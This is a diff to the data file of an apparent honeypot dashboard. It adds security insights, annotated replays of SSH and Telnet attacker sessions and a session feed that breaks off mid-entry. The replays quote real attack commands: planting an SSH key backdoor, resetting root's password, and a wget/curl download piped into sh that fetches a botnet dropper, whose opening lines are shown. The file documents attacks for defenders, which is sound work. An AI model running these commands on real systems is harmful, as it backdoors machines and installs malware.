@@ -800,14 +800,14 @@
    "help": "Router/IoT shell escape: tries to break out of a restricted menu."
   },
   {
-   "cmd": "enable",
-   "n": 138,
-   "help": "Router/IoT shell escape: tries to reach a privileged prompt."
-  },
-  {
    "cmd": "sh",
    "n": 138,
    "help": "Starts a shell, typical first step of IoT botnets."
+  },
+  {
+   "cmd": "enable",
+   "n": 138,
+   "help": "Router/IoT shell escape: tries to reach a privileged prompt."
   },
   {
    "cmd": "linuxshell",
@@ -830,14 +830,14 @@
    "help": "Asks which OS and CPU type this is, to pick the right malware build."
   },
   {
-   "cmd": "crontab -l",
-   "n": 103,
-   "help": "Checks scheduled jobs, often to add one that restarts the malware."
-  },
-  {
    "cmd": "cat /proc/cpuinfo | grep model | grep name | wc -l",
    "n": 103,
    "help": "Counts CPU cores: is this machine worth using for cryptomining?"
+  },
+  {
+   "cmd": "crontab -l",
+   "n": 103,
+   "help": "Checks scheduled jobs, often to add one that restarts the malware."
   }
  ],
  "clients": [
@@ -873,6 +873,4580 @@
    "name": "PuTTY_Release_0.62",
    "n": 3
   }
+ ],
+ "insights": [
+  {
+   "big": "91%",
+   "title": "One toolkit planted almost every backdoor",
+   "text": "135 of the 148 sessions that installed an SSH key used the same client fingerprint (HASSH f555226d…, libssh_0.9.6), yet came from 126 different addresses in 36 countries. That is one botnet, not hundreds of attackers.",
+   "so_what": "Block or alert on the fingerprint, not the IP address: IPs rotate, the tool doesn't."
+  },
+  {
+   "big": "147/150",
+   "title": "Telnet is how IoT botnets spread; SSH is for server backdoors",
+   "text": "147 of 150 botnet-infection sessions arrived over Telnet, while 150 of 150 backdoor sessions used SSH. Two different attacker economies use two protocols.",
+   "so_what": "Turn Telnet off everywhere. Routers and cameras that still expose it get recruited into botnets."
+  },
+  {
+   "big": "50%",
+   "title": "Half of the passwords that worked were trivially simple",
+   "text": "Of 564 successful logins with a known password type, 282 used only lowercase letters or only digits (107 were digits only). The publisher hides the passwords themselves, but their shape is clear.",
+   "so_what": "Ban password login on internet-facing SSH. Keys only, and no default device passwords."
+  },
+  {
+   "big": "94%",
+   "title": "Attackers scan from one machine and host malware on another",
+   "text": "In 126 of the 134 sessions that contacted a download server, that server was a different machine from the one attacking. Blocking the scanner's IP does not stop the payload.",
+   "so_what": "Watch outbound traffic: a server suddenly running wget or curl to an unknown host is a red flag."
+  }
+ ],
+ "replays": [
+  {
+   "id": "sess_fc0417ae0800",
+   "title": "Backdoor via SSH keys",
+   "label": "Persistence setup",
+   "protocol": "ssh",
+   "country": "Singapore",
+   "client": "libssh_0.9.6",
+   "start": "2026-09-07T13:22:26Z",
+   "duration": 301,
+   "session_techniques": [
+    "T1078",
+    "T1059.004",
+    "T1082",
+    "T1033",
+    "T1057",
+    "T1098.004",
+    "T1098",
+    "T1222.002",
+    "T1070.004",
+    "T1105"
+   ],
+   "steps": [
+    {
+     "cmd": "cd ~; chattr -ia .ssh; lockr -ia .ssh",
+     "id": "T1222.002",
+     "tech": "File and Directory Permissions Modification: Linux",
+     "help": "Removes the 'immutable' lock on .ssh so it can be overwritten."
+    },
+    {
+     "cmd": "cd ~ && rm -rf .ssh && mkdir .ssh && echo \"[REDACTED_SSH_KEY]\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~",
+     "id": "T1098.004",
+     "tech": "Account Manipulation: SSH Authorized Keys",
+     "help": "Wipes the SSH key folder and installs the attacker's own key: a backdoor that survives a password change."
+    },
+    {
+     "cmd": "cat /proc/cpuinfo | grep name | wc -l",
+     "id": "T1082",
+     "tech": "System Information Discovery",
+     "help": "Reads the CPU model and core count: is this machine worth using?"
+    },
+    {
+     "cmd": "echo \"root:[REDACTED_CREDENTIAL]\"|chpasswd|bash",
+     "id": "T1098",
+     "tech": "Account Manipulation",
+     "help": "Changes root's password, locking the real owner out."
+    },
+    {
+     "cmd": "cat /proc/cpuinfo | grep name | head -n 1 | awk '{print $4,$5,$6,$7,$8,$9;}'",
+     "id": "T1082",
+     "tech": "System Information Discovery",
+     "help": "Reads the CPU model and core count: is this machine worth using?"
+    },
+    {
+     "cmd": "free -m | grep Mem | awk '{print $2 ,$3, $4, $5, $6, $7}'",
+     "id": "T1082",
+     "tech": "System Information Discovery",
+     "help": "Checks how much memory the machine has."
+    },
+    {
+     "cmd": "ls -lh $(which ls)",
+     "id": "T1497",
+     "tech": "Virtualization/Sandbox Evasion",
+     "help": "Checks whether 'ls' is a real program or a honeypot's fake."
+    },
+    {
+     "cmd": "crontab -l",
+     "id": "T1082",
+     "tech": "System Information Discovery",
+     "help": "Lists scheduled jobs, often before adding its own."
+    },
+    {
+     "cmd": "w",
+     "id": "T1033",
+     "tech": "System Owner/User Discovery",
+     "help": "Lists who else is logged in: is anyone watching?"
+    },
+    {
+     "cmd": "uname -m",
+     "id": "T1082",
+     "tech": "System Information Discovery",
+     "help": "Asks for the OS and CPU architecture, to pick the right malware build."
+    },
+    {
+     "cmd": "cat /proc/cpuinfo | grep model | grep name | wc -l",
+     "id": "T1082",
+     "tech": "System Information Discovery",
+     "help": "Reads the CPU model and core count: is this machine worth using?"
+    },
+    {
+     "cmd": "top",
+     "id": "T1057",
+     "tech": "Process Discovery",
+     "help": "Shows running processes and CPU load."
+    }
+   ]
+  },
+  {
+   "id": "sess_de6fab4bf03c",
+   "title": "IoT botnet infection over Telnet",
+   "label": "Botnet propagation",
+   "protocol": "telnet",
+   "country": "United States",
+   "client": "not announced (Telnet)",
+   "start": "2026-10-08T14:17:23Z",
+   "duration": 62,
+   "session_techniques": [
+    "T1078",
+    "T1059.004",
+    "T1105",
+    "T1082",
+    "T1222.002",
+    "T1070.004"
+   ],
+   "steps": [
+    {
+     "cmd": "echo SHELL_TEST",
+     "id": "T1059.004",
+     "tech": "Command and Scripting Interpreter: Unix Shell",
+     "help": "Tests that commands run and output comes back: a scripted shell check."
+    },
+    {
+     "cmd": "/bin/busybox TEST",
+     "id": "T1059.004",
+     "tech": "Command and Scripting Interpreter: Unix Shell",
+     "help": "Checks that BusyBox exists: the toolbox found on almost every router and IoT device."
+    },
+    {
+     "cmd": "cat /proc",
+     "id": "T1082",
+     "tech": "System Information Discovery",
+     "help": "Peeks at system information under /proc."
+    },
+    {
+     "cmd": "./",
+     "id": "T1059.004",
+     "tech": "Command and Scripting Interpreter: Unix Shell",
+     "help": "Probes how the shell reacts to running something from the current folder."
+    },
+    {
+     "cmd": "echo WRITABLE >/tmp/.testfile 2>&1",
+     "id": "T1083",
+     "tech": "File and Directory Discovery",
+     "help": "Tests which folders it can write to, to know where to drop malware."
+    },
+    {
+     "cmd": "ls -l /tmp/.testfile 2>&1",
+     "id": "T1083",
+     "tech": "File and Directory Discovery",
+     "help": "Confirms the test file was written."
+    },
+    {
+     "cmd": "echo WRITABLE >/var/tmp/.testfile 2>&1",
+     "id": "T1083",
+     "tech": "File and Directory Discovery",
+     "help": "Tests which folders it can write to, to know where to drop malware."
+    },
+    {
+     "cmd": "ls -l /var/tmp/.testfile 2>&1",
+     "id": "T1083",
+     "tech": "File and Directory Discovery",
+     "help": "Confirms the test file was written."
+    },
+    {
+     "cmd": "rm -f /var/tmp/.testfile",
+     "id": "T1070.004",
+     "tech": "Indicator Removal: File Deletion",
+     "help": "Deletes its test file to leave fewer traces."
+    },
+    {
+     "cmd": "cd /var/tmp",
+     "id": "",
+     "tech": "",
+     "help": "Moves to another folder."
+    },
+    {
+     "cmd": "cd /tmp||cd /var/tmp||cd /; (wget -q -O- [REDACTED_URL] | sh || curl -s [REDACTED_URL] | sh)",
+     "id": "T1105",
+     "tech": "Ingress Tool Transfer",
+     "help": "Downloads a script from the attacker's server and pipes it straight into the shell."
+    },
+    {
+     "cmd": "#!/bin/bash\nulimit -n 1024 2>/dev/null || true\ncp /bin/busybox /tmp/ || cp /bin/busybox /var/tmp/ || cp /bin/busybox /var/run/ || cp /bin/busybox /run/ || cp /bin/busybox /dev/shm/ || cp /bin/busybox ",
+     "id": "T1059.004",
+     "tech": "Command and Scripting Interpreter: Unix Shell",
+     "help": "The downloaded script itself, as the fake shell received it: it copies BusyBox and prepares to launch the malware."
+    },
+    {
+     "cmd": "echo INFECT_CHECK",
+     "id": "T1059.004",
+     "tech": "Command and Scripting Interpreter: Unix Shell",
+     "help": "Tests that commands run and output comes back: a scripted shell check."
+    }
+   ]
+  },
+  {
+   "id": "sess_4d9c365c02cd",
+   "title": "Reconnaissance: hunting for valuables",
+   "label": "Reconnaissance",
+   "protocol": "ssh",
+   "country": "Hong Kong",
+   "client": "libssh2_1.11.0",
+   "start": "2026-09-01T06:18:22Z",
+   "duration": 93,
+   "session_techniques": [
+    "T1110.001",
+    "T1078",
+    "T1082",
+    "T1057",
+    "T1016"
+   ],
+   "steps": [
+    {
+     "cmd": "/ip cloud print",
+     "id": "T1082",
+     "tech": "System Information Discovery",
+     "help": "A MikroTik router command: checks whether this is a router."
+    },
+    {
+     "cmd": "ifconfig",
+     "id": "T1016",
+     "tech": "System Network Configuration Discovery",
+     "help": "Reads the network interfaces and addresses."
+    },
+    {
+     "cmd": "uname -a",
+     "id": "T1082",
+     "tech": "System Information Discovery",
+     "help": "Asks for the OS and CPU architecture, to pick the right malware build."
+    },
+    {
+     "cmd": "cat /proc/cpuinfo",
+     "id": "T1082",
+     "tech": "System Information Discovery",
+     "help": "Reads the CPU model and core count: is this machine worth using?"
+    },
+    {
+     "cmd": "ps | grep '[Mm]iner'",
+     "id": "T1057",
+     "tech": "Process Discovery",
+     "help": "Looks for running cryptominers: is someone else already using this machine?"
+    },
+    {
+     "cmd": "ps -ef | grep '[Mm]iner'",
+     "id": "T1057",
+     "tech": "Process Discovery",
+     "help": "Looks for running cryptominers: is someone else already using this machine?"
+    },
+    {
+     "cmd": "ls -la ~/.local/share/TelegramDesktop/tdata /home/[USER]/.local/share/TelegramDesktop/tdata /dev/ttyGSM* /dev/ttyUSB-mod* /var/spool/sms/* /var/log/smsd.log /etc/smsd.conf* /usr/bin/qmuxd /var/qmux_co",
+     "id": "T1083",
+     "tech": "File and Directory Discovery",
+     "help": "Looks for Telegram session files and SMS modems: data worth stealing or reselling."
+    },
+    {
+     "cmd": "locate D877F783D5D3EF8Cs",
+     "id": "T1083",
+     "tech": "File and Directory Discovery",
+     "help": "Searches the disk for a specific file, probably a marker left by its own or a rival's malware."
+    },
+    {
+     "cmd": "echo Hi | cat -n",
+     "id": "T1059.004",
+     "tech": "Command and Scripting Interpreter: Unix Shell",
+     "help": "Tests that commands run and output comes back: a scripted shell check."
+    }
+   ]
+  }
+ ],
+ "feed": [
+  [
+   "2026-08-30 11:40",
+   "704",
+   "Vietnam",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-08-30 15:17",
+   "376",
+   "Israel",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-08-30 21:05",
+   "690",
+   "Seychelles",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-08-31 07:13",
+   "156",
+   "China",
+   "ssh",
+   "Payload drop"
+  ],
+  [
+   "2026-08-31 13:04",
+   "840",
+   "United States",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-01 05:43",
+   "840",
+   "United States",
+   "ssh",
+   "Botnet propagation"
+  ],
+  [
+   "2026-09-01 06:18",
+   "344",
+   "Hong Kong",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-02 01:33",
+   "344",
+   "Hong Kong",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-03 01:57",
+   "056",
+   "Belgium",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-09-04 09:08",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-05 11:12",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-06 06:49",
+   "643",
+   "Russian Federation",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-06 15:05",
+   "156",
+   "China",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-07 13:22",
+   "702",
+   "Singapore",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-07 18:23",
+   "840",
+   "United States",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-09-07 22:14",
+   "410",
+   "South Korea",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-07 22:56",
+   "498",
+   "Moldova",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-09-07 23:46",
+   "156",
+   "China",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-08 06:35",
+   "752",
+   "Sweden",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-09-08 14:26",
+   "276",
+   "Germany",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-08 19:53",
+   "276",
+   "Germany",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-08 23:38",
+   "276",
+   "Germany",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-09 00:18",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-09 00:19",
+   "840",
+   "United States",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-09-09 00:22",
+   "840",
+   "United States",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-09-09 01:27",
+   "276",
+   "Germany",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-09 11:07",
+   "704",
+   "Vietnam",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-09 14:43",
+   "",
+   "Unknown",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-09-09 14:51",
+   "826",
+   "United Kingdom",
+   "ssh",
+   "Botnet propagation"
+  ],
+  [
+   "2026-09-09 19:32",
+   "840",
+   "United States",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-09-09 22:46",
+   "840",
+   "United States",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-11 11:46",
+   "250",
+   "France",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-11 23:55",
+   "156",
+   "China",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-13 01:58",
+   "156",
+   "China",
+   "ssh",
+   "Payload drop"
+  ],
+  [
+   "2026-09-13 04:55",
+   "410",
+   "South Korea",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-09-13 04:56",
+   "840",
+   "United States",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-13 09:14",
+   "840",
+   "United States",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-09-13 09:48",
+   "840",
+   "United States",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-13 23:58",
+   "156",
+   "China",
+   "ssh",
+   "Payload drop"
+  ],
+  [
+   "2026-09-14 04:17",
+   "410",
+   "South Korea",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-14 13:37",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-15 00:39",
+   "840",
+   "United States",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-09-15 05:27",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-15 12:00",
+   "702",
+   "Singapore",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-15 14:54",
+   "410",
+   "South Korea",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-15 17:39",
+   "356",
+   "India",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-15 18:16",
+   "",
+   "Unknown",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-16 14:53",
+   "690",
+   "Seychelles",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-16 15:44",
+   "840",
+   "United States",
+   "ssh",
+   "Payload drop"
+  ],
+  [
+   "2026-09-17 08:20",
+   "826",
+   "United Kingdom",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-17 09:58",
+   "840",
+   "United States",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-17 13:46",
+   "364",
+   "Iran",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-17 13:55",
+   "360",
+   "Indonesia",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-18 05:54",
+   "586",
+   "Pakistan",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-18 10:13",
+   "528",
+   "Netherlands",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-18 11:22",
+   "528",
+   "Netherlands",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-18 12:34",
+   "528",
+   "Netherlands",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-18 17:18",
+   "528",
+   "Netherlands",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-18 19:00",
+   "840",
+   "United States",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-19 19:53",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-20 04:07",
+   "276",
+   "Germany",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-20 04:59",
+   "276",
+   "Germany",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-09-20 07:54",
+   "360",
+   "Indonesia",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-20 09:49",
+   "840",
+   "United States",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-20 16:42",
+   "804",
+   "Ukraine",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-09-20 19:49",
+   "702",
+   "Singapore",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-21 01:09",
+   "840",
+   "United States",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-09-21 04:19",
+   "840",
+   "United States",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-09-21 09:27",
+   "156",
+   "China",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-22 08:06",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-22 17:14",
+   "410",
+   "South Korea",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-22 20:08",
+   "643",
+   "Russian Federation",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-22 20:20",
+   "156",
+   "China",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-09-23 02:35",
+   "276",
+   "Germany",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-09-23 06:22",
+   "276",
+   "Germany",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-09-23 07:21",
+   "276",
+   "Germany",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-09-23 07:39",
+   "704",
+   "Vietnam",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-23 08:11",
+   "276",
+   "Germany",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-09-23 11:51",
+   "826",
+   "United Kingdom",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-09-23 12:15",
+   "826",
+   "United Kingdom",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-09-24 03:54",
+   "276",
+   "Germany",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-09-24 03:54",
+   "276",
+   "Germany",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-24 07:48",
+   "840",
+   "United States",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-24 09:14",
+   "410",
+   "South Korea",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-24 17:13",
+   "690",
+   "Seychelles",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-09-24 19:04",
+   "484",
+   "Mexico",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-24 22:08",
+   "158",
+   "Taiwan",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-25 02:59",
+   "690",
+   "Seychelles",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-09-25 04:26",
+   "344",
+   "Hong Kong",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-25 07:39",
+   "276",
+   "Germany",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-09-25 08:35",
+   "643",
+   "Russian Federation",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-25 14:10",
+   "410",
+   "South Korea",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-25 15:19",
+   "076",
+   "Brazil",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-25 18:38",
+   "704",
+   "Vietnam",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-26 14:48",
+   "690",
+   "Seychelles",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-09-26 19:55",
+   "410",
+   "South Korea",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-09-27 03:00",
+   "643",
+   "Russian Federation",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-09-27 09:55",
+   "076",
+   "Brazil",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-27 13:48",
+   "156",
+   "China",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-09-27 20:14",
+   "276",
+   "Germany",
+   "telnet",
+   "Payload drop"
+  ],
+  [
+   "2026-09-29 01:39",
+   "156",
+   "China",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-29 03:28",
+   "276",
+   "Germany",
+   "ssh",
+   "Payload drop"
+  ],
+  [
+   "2026-09-29 04:51",
+   "840",
+   "United States",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-29 07:03",
+   "840",
+   "United States",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-09-29 07:35",
+   "360",
+   "Indonesia",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-29 08:31",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-09-29 12:40",
+   "643",
+   "Russian Federation",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-29 23:20",
+   "356",
+   "India",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-29 23:46",
+   "646",
+   "Rwanda",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-30 00:00",
+   "646",
+   "Rwanda",
+   "?",
+   "Payload drop"
+  ],
+  [
+   "2026-09-30 00:53",
+   "702",
+   "Singapore",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-09-30 20:35",
+   "704",
+   "Vietnam",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-02 08:25",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-03 00:12",
+   "826",
+   "United Kingdom",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-03 07:32",
+   "826",
+   "United Kingdom",
+   "ssh",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-03 13:46",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-03 21:26",
+   "826",
+   "United Kingdom",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-03 21:44",
+   "826",
+   "United Kingdom",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-03 22:32",
+   "",
+   "Unknown",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-10-03 22:44",
+   "840",
+   "United States",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-04 02:02",
+   "643",
+   "Russian Federation",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-04 03:11",
+   "344",
+   "Hong Kong",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-04 05:36",
+   "702",
+   "Singapore",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-04 07:12",
+   "156",
+   "China",
+   "ssh",
+   "Defense evasion"
+  ],
+  [
+   "2026-10-04 13:57",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-04 18:17",
+   "840",
+   "United States",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-05 00:50",
+   "344",
+   "Hong Kong",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-05 21:19",
+   "804",
+   "Ukraine",
+   "telnet",
+   "Credential brute force (login only)"
+  ],
+  [
+   "2026-10-06 02:15",
+   "276",
+   "Germany",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-06 04:28",
+   "156",
+   "China",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-06 06:21",
+   "410",
+   "South Korea",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-06 07:57",
+   "156",
+   "China",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-06 10:33",
+   "156",
+   "China",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-06 11:52",
+   "690",
+   "Seychelles",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-06 11:52",
+   "156",
+   "China",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-06 16:53",
+   "356",
+   "India",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-06 21:31",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-06 21:31",
+   "702",
+   "Singapore",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-07 09:43",
+   "826",
+   "United Kingdom",
+   "ssh",
+   "Proxy / tunnel abuse"
+  ],
+  [
+   "2026-10-07 12:24",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-07 17:57",
+   "380",
+   "Italy",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-07 23:00",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-08 05:16",
+   "356",
+   "India",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-08 05:51",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-08 07:27",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-08 07:30",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-08 08:05",
+   "840",
+   "United States",
+   "ssh",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-08 09:42",
+   "840",
+   "United States",
+   "telnet",
+   "Unclassified"
+  ],
+  [
+   "2026-10-08 12:22",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-08 14:17",
+   "840",
+   "United States",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-09 06:43",
+   "643",
+   "Russian Federation",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-09 06:43",
+   "050",
+   "Bangladesh",
+   "ssh",
+   "Persistence setup"
+  ],
+  [
+   "2026-10-09 12:15",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-09 14:58",
+   "704",
+   "Vietnam",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-09 15:13",
+   "704",
+   "Vietnam",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-09 15:14",
+   "704",
+   "Vietnam",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-09 21:41",
+   "348",
+   "Hungary",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-09 21:45",
+   "348",
+   "Hungary",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-10 01:05",
+   "752",
+   "Sweden",
+   "ssh",
+   "Unclassified"
+  ],
+  [
+   "2026-10-10 07:12",
+   "840",
+   "United States",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-10 11:29",
+   "",
+   "Unknown",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-10 11:41",
+   "",
+   "Unknown",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-10 11:55",
+   "410",
+   "South Korea",
+   "telnet",
+   "Botnet propagation"
+  ],
+  [
+   "2026-10-10 12:32",
+   "",
+   "Unknown",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-10 14:21",
+   "",
+   "Unknown",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-10 16:17",
+   "",
+   "Unknown",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
+   "2026-10-10 17:23",
+   "",
+   "Unknown",
+   "telnet",
+   "Reconnaissance"
+  ],
+  [
